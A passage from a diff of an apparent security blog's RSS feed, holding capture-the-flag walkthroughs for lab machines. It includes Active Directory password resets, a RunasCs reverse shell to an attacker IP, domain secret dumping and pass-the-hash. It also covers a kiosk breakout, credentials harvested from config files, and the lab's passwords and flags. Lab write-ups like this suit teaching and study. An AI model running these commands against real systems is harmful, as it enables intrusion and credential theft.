+</span></span></span><span style="display:flex;"><span>  set password <span style="color:#e6db74">&#39;m.kelly&#39;</span> <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="Reset m.kelly password" loading="lazy" src="/images/hsm/gearvault/34.png"></p>
+<p>Then I connected over WinRM:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i DC01.gearvault.local -u m.kelly -p <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="WinRM as m.kelly" loading="lazy" src="/images/hsm/gearvault/35.png"></p>
+<p><img alt="m.kelly shell" loading="lazy" src="/images/hsm/gearvault/36.png"></p>
+<hr>
+<h3 id="mkelly--csanches">m.kelly → c.sanches</h3>
+<p>I knew administrators logged directly into the Domain Controller and kept tools, scripts, and scheduled maintenance jobs in <code>C:\IT</code>, but <code>m.kelly</code> had no read access to that directory.</p>
+<p><img alt="C:\\IT access denied" loading="lazy" src="/images/hsm/gearvault/37.png"></p>
+<p>BloodHound showed that <code>c.sanches</code> was a member of the IT admins group, making that account the next target.</p>
+<p><img alt="c.sanches in IT admins" loading="lazy" src="/images/hsm/gearvault/38.png"></p>
+<p><code>c.sanches</code> was not a member of Remote Management Users, so WinRM would not work. I reset the password and used RunasCs to run commands in that user&rsquo;s context instead.</p>
+<p><img alt="RunasCs note" loading="lazy" src="/images/hsm/gearvault/39.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host DC01.gearvault.local -d gearvault.local <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -u <span style="color:#e6db74">&#39;b.brown&#39;</span> -p <span style="color:#e6db74">&#39;BrowN!!!2026&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  set password <span style="color:#e6db74">&#39;c.sanches&#39;</span> <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="Reset c.sanches password" loading="lazy" src="/images/hsm/gearvault/40.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>./RunasCs.exe c.sanches Password123! cmd.exe -r <span style="color:#ae81ff">192.168</span>.211.<span style="color:#ae81ff">2</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">2491</span> -l <span style="color:#ae81ff">2</span>
+</span></span></code></pre></div><p><img alt="RunasCs" loading="lazy" src="/images/hsm/gearvault/41.png"></p>
+<p><img alt="Shell as c.sanches" loading="lazy" src="/images/hsm/gearvault/42.png"></p>
+<hr>
+<h3 id="cit-recruitment">C:\IT Recruitment</h3>
+<p>Inside <code>C:\IT</code> I found three directories:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Logs
+</span></span><span style="display:flex;"><span>Scripts
+</span></span><span style="display:flex;"><span>Tools
+</span></span></code></pre></div><p><img alt="C:\\IT directories" loading="lazy" src="/images/hsm/gearvault/43.png"></p>
+<p>Recursively listing them showed a backup script:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>Get-ChildItem -Recurse
+</span></span></code></pre></div><p><img alt="C:\\IT recursive listing" loading="lazy" src="/images/hsm/gearvault/44.png"></p>
+<p><code>Backup-SystemSTate.ps1</code> contained credentials for <code>svc-backup</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Backup#Svc2026
+</span></span></code></pre></div><p><img alt="Backup script credentials" loading="lazy" src="/images/hsm/gearvault/45.png"></p>
+<p>The account was disabled:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.gearvault.local -u svc-backup -p <span style="color:#e6db74">&#39;Backup#Svc2026&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="svc-backup disabled" loading="lazy" src="/images/hsm/gearvault/46.png"></p>
+<p>BloodHound confirmed the same.</p>
+<p><img alt="BloodHound disabled account" loading="lazy" src="/images/hsm/gearvault/47.png"></p>
+<p>In <code>C:\IT\Tools</code> there was a helper named <code>Unlock-Account.exe</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>PS C:\IT&gt; dir
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    Directory<span style="color:#960050;background-color:#1e0010">:</span> C:\IT
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Mode          LastWriteTime         Length Name
+</span></span><span style="display:flex;"><span>----          -------------         ------ ----
+</span></span><span style="display:flex;"><span>d-----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">18</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">9</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">02</span> AM                Logs
+</span></span><span style="display:flex;"><span>d-----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">9</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">4</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">22</span> PM                Scripts
+</span></span><span style="display:flex;"><span>d-----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">17</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">20</span> PM                Tools
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PS C:\IT&gt; cd Tools
+</span></span><span style="display:flex;"><span>PS C:\IT\Tools&gt; dir
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    Directory<span style="color:#960050;background-color:#1e0010">:</span> C:\IT\Tools
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Mode          LastWriteTime         Length Name
+</span></span><span style="display:flex;"><span>----          -------------         ------ ----
+</span></span><span style="display:flex;"><span>-a----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">7</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">7</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">02</span> PM          <span style="color:#ae81ff">32256</span> ntrights.exe
+</span></span><span style="display:flex;"><span>-a----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">17</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">20</span> PM           <span style="color:#ae81ff">5120</span> Unlock-Account.exe
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PS C:\IT\Tools&gt; ./Unlock-Account.exe svc-backup
+</span></span><span style="display:flex;"><span>enabled + unlocked<span style="color:#960050;background-color:#1e0010">:</span> svc-backup
+</span></span></code></pre></div><p><img alt="Unlock account" loading="lazy" src="/images/hsm/gearvault/48.png"></p>
+<p>NetExec now authenticated successfully.</p>
+<p><img alt="svc-backup works" loading="lazy" src="/images/hsm/gearvault/49.png"></p>
+<hr>
+<h3 id="domain-controller-administrator-access">Domain Controller Administrator Access</h3>
+<p>The <code>svc-backup</code> account had backup privileges, so I used the NetExec <code>backup_operator</code> module to dump the Domain Controller secrets:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.gearvault.local -u <span style="color:#e6db74">&#39;svc-backup&#39;</span> -p <span style="color:#e6db74">&#39;Backup#Svc2026&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --smb-timeout <span style="color:#ae81ff">30</span> -M backup_operator
+</span></span></code></pre></div><p><img alt="backup_operator module" loading="lazy" src="/images/hsm/gearvault/50.png"></p>
+<p>This returned the Administrator hash:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>dd8b98b5c8b8465dcee4360c9581aca9
+</span></span></code></pre></div><p>I authenticated with the hash using evil-winrm-py:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i DC01.gearvault.local -u Administrator -H <span style="color:#e6db74">&#39;dd8b98b5c8b8465dcee4360c9581aca9&#39;</span>
+</span></span></code></pre></div><p><img alt="Administrator shell" loading="lazy" src="/images/hsm/gearvault/51.png"></p>
+<p><img alt="Privileges" loading="lazy" src="/images/hsm/gearvault/53.png"></p>
+<p><img alt="Final shell" loading="lazy" src="/images/hsm/gearvault/54.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shop_svc:sysadmin via db_owner escalation
+</span></span><span style="display:flex;"><span>b.brown:BrowN!!!2026
+</span></span><span style="display:flex;"><span>m.kelly:Password123!
+</span></span><span style="display:flex;"><span>c.sanches:Password123!
+</span></span><span style="display:flex;"><span>svc-backup:Backup#Svc2026
+</span></span><span style="display:flex;"><span>Administrator:dd8b98b5c8b8465dcee4360c9581aca9
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:FLAG[sqli_t0_rce_0n_web01]
+</span></span><span style="display:flex;"><span>root:FLAG[SeBackupPrivilege_ftw]
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Kiosk - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/kiosk/</link>
       <pubDate>Wed, 26 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/kiosk/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; Medium&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; Windows&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.84.107&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.0.23.202&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to assess DarkHaven&amp;rsquo;s Virtual Desktop Infrastructure (VDI), escape the restricted kiosk environment, obtain additional credentials, and escalate privileges to Administrator.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.0.23.202 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE       REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http          syn-ack Microsoft IIS httpd 10.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   Supported Methods: OPTIONS TRACE GET HEAD POST
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Potentially risky methods: TRACE
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Microsoft-IIS/10.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: IIS Windows Server
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;445/tcp  open  microsoft-ds? syn-ack
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3389/tcp open  ms-wbt-server syn-ack Microsoft Terminal Services
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| rdp-ntlm-info:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   Target_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   NetBIOS_Domain_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   NetBIOS_Computer_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   DNS_Domain_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   DNS_Computer_Name: EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   Product_Version: 10.0.17763
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  System_Time: 2026-08-23T02:31:43+00:00
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_ssl-date: 2026-08-23T02:32:03+00:00; -8s from scanner time.
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssl-cert: Subject: commonName=EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| Issuer: commonName=EC2AMAZ-0536LUM
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;5985/tcp open  http          syn-ack Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Microsoft-HTTPAPI/2.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Not Found
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The port scan revealed the following services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the DarkHaven machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> Medium</li>
+<li><strong>OS:</strong> Windows</li>
+<li><strong>Attacker IP:</strong> <code>10.200.84.107</code></li>
+<li><strong>Target IP:</strong> <code>10.0.23.202</code></li>
+</ul>
+<p>The objective was to assess DarkHaven&rsquo;s Virtual Desktop Infrastructure (VDI), escape the restricted kiosk environment, obtain additional credentials, and escalate privileges to Administrator.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.0.23.202 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE       REASON  VERSION
+</span></span><span style="display:flex;"><span>80/tcp   open  http          syn-ack Microsoft IIS httpd 10.0
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|   Supported Methods: OPTIONS TRACE GET HEAD POST
+</span></span><span style="display:flex;"><span>|_  Potentially risky methods: TRACE
+</span></span><span style="display:flex;"><span>|_http-server-header: Microsoft-IIS/10.0
+</span></span><span style="display:flex;"><span>|_http-title: IIS Windows Server
+</span></span><span style="display:flex;"><span>445/tcp  open  microsoft-ds? syn-ack
+</span></span><span style="display:flex;"><span>3389/tcp open  ms-wbt-server syn-ack Microsoft Terminal Services
+</span></span><span style="display:flex;"><span>| rdp-ntlm-info:
+</span></span><span style="display:flex;"><span>|   Target_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   NetBIOS_Domain_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   NetBIOS_Computer_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   DNS_Domain_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   DNS_Computer_Name: EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>|   Product_Version: 10.0.17763
+</span></span><span style="display:flex;"><span>|_  System_Time: 2026-08-23T02:31:43+00:00
+</span></span><span style="display:flex;"><span>|_ssl-date: 2026-08-23T02:32:03+00:00; -8s from scanner time.
+</span></span><span style="display:flex;"><span>| ssl-cert: Subject: commonName=EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>| Issuer: commonName=EC2AMAZ-0536LUM
+</span></span><span style="display:flex;"><span>5985/tcp open  http          syn-ack Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+</span></span><span style="display:flex;"><span>|_http-server-header: Microsoft-HTTPAPI/2.0
+</span></span><span style="display:flex;"><span>|_http-title: Not Found
+</span></span><span style="display:flex;"><span>Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+</span></span></code></pre></div><p>The port scan revealed the following services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>80</td>
+					<td>HTTP</td>
+					<td>Microsoft IIS httpd 10.0</td>
+			</tr>
+			<tr>
+					<td>445</td>
+					<td>SMB</td>
+					<td>Microsoft-DS</td>
+			</tr>
+			<tr>
+					<td>3389</td>
+					<td>RDP</td>
+					<td>Microsoft Terminal Services</td>
+			</tr>
+			<tr>
+					<td>5985</td>
+					<td>WinRM</td>
+					<td>Microsoft HTTPAPI httpd 2.0</td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h3 id="remote-desktop-rdp--vdi-breakout">Remote Desktop (RDP) &amp; VDI Breakout</h3>
+<p>Using the supplied credentials, I connected to the RDP service. Although the first connection attempt failed, the second succeeded (the machine author noted that the VDI environment may occasionally be unstable).</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>xfreerdp /v:10.0.23.202 /u:vdiuser /p:<span style="color:#e6db74">&#39;VDI@DH2024!&#39;</span> /dynamic-resolution
+</span></span></code></pre></div><p>Instead of a standard Windows desktop, the session opened a restricted kiosk application.</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/weird_app.png"></p>
+<hr>
+<h3 id="print-dialog-breakout">Print Dialog Breakout</h3>
+<p>Right-clicking inside the kiosk application exposed a context menu. Selecting Print, followed by Find Printer, launched Windows File Explorer, providing a path to escape the restricted interface.</p>
+<p><img alt="Click Right" loading="lazy" src="/images/hsm/kiosk/right_click.png"></p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/find_printers.png"></p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/open_explorer.png"></p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/put_powershell_path.png"></p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/powershell_vdi.png"></p>
+<hr>
+<h3 id="file-system-enumeration">File System Enumeration</h3>
+<p>After obtaining a PowerShell session as <code>vdiuser</code>, I began enumerating the filesystem. Reviewing the contents of <code>C:\</code> revealed several interesting directories.</p>
+<p><img alt="Root Directories" loading="lazy" src="/images/hsm/kiosk/dirs_root.png"></p>
+<p>One of them, <code>C:\KioskData</code>, contained a configuration file named <code>kiosk.ini</code>. The file stored plaintext configuration settings along with credentials for internal service and database accounts.</p>
+<p><img alt="kiosk.ini" loading="lazy" src="/images/hsm/kiosk/kiosk_ini.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ini" data-lang="ini"><span style="display:flex;"><span><span style="color:#66d9ef">[ServiceAccount]</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">username</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">svc_monitoring</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">password</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">M0n1tor@gent#7!</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">domain</span>   <span style="color:#f92672">=</span> <span style="color:#e6db74">darkhaven.tech</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">[Database]</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">db_server</span>   <span style="color:#f92672">=</span> <span style="color:#e6db74">sql.ext.darkhaven.local</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">db_name</span>     <span style="color:#f92672">=</span> <span style="color:#e6db74">KioskReports</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">db_user</span>     <span style="color:#f92672">=</span> <span style="color:#e6db74">sql_svc</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">db_password</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">SqLS3rvic3!</span>
+</span></span></code></pre></div><p>Although these credentials were useful for understanding the environment, they were not directly usable for local privilege escalation.</p>
+<p>A standard Windows enumeration step is checking <code>C:\Windows\Panther\</code>, which often contains unattended installation files left behind after deployment. Inside this directory, <code>unattend.xml</code> contained a Base64-encoded password.</p>
+<p><img alt="unattend.xml" loading="lazy" src="/images/hsm/kiosk/unattned_xml.png"></p>
+<p>The encoded value was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>UwB2AGMAXwBEAEgAIQAyADAAMgA0AA==
+</span></span></code></pre></div><p>Decoding it revealed the password:</p>
+<p><img alt="Decode base64" loading="lazy" src="/images/hsm/kiosk/base64_decode.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;UwB2AGMAXwBEAEgAIQAyADAAMgA0AA==&#34;</span> | base64 -d
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Svc_DH!2024
+</span></span></code></pre></div><p>This password belonged to the local user <code>svcuser</code>, providing the next step toward privilege escalation.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="user-switch-svcuser">User Switch (<code>svcuser</code>)</h3>
+<p>Using the extracted credentials (<code>WORKGROUP\svcuser</code> : <code>Svc_DH!2024</code>), a new PowerShell process was spawned under <code>svcuser</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>runas /user<span style="color:#960050;background-color:#1e0010">:</span>WORKGROUP\svcuser powershell.exe
+</span></span></code></pre></div><p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/powershell_svcuser.png"></p>
+<hr>
+<h2 id="post-exploitation">Post-Exploitation</h2>
+<h3 id="local-enumeration">Local Enumeration</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>whoami
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># workgroup\svcuser</span>
+</span></span></code></pre></div><p>Enumerating running services revealed a custom background service:</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/search_service.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>Get-Service | Where-Object {$_.DisplayName <span style="color:#f92672">-like</span> <span style="color:#e6db74">&#34;*kiosk*&#34;</span>}
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DH_KioskMonitor
+</span></span></code></pre></div><p>Inspecting the service configuration revealed the executable path</p>
+<ul>
+<li><code>C:\Program Files\Darkheaven Kiosk Services</code></li>
+</ul>
+<p><img alt="Machine Information" loading="lazy" src="/images/hsm/kiosk/svc_binary.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>sc.exe qc DH_KioskMonitor
+</span></span></code></pre></div><p>Checking the permissions on the service directory with <code>icacls</code> confirmed that <code>svcuser</code> had <code>Modify</code> permissions, allowing the service executable to be replaced.</p>
+<p><img alt="Service Permission" loading="lazy" src="/images/hsm/kiosk/svc_perm.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>icacls.exe <span style="color:#e6db74">&#34;C:\Program Files\Darkheaven Kiosk Services&#34;</span>
+</span></span></code></pre></div><hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
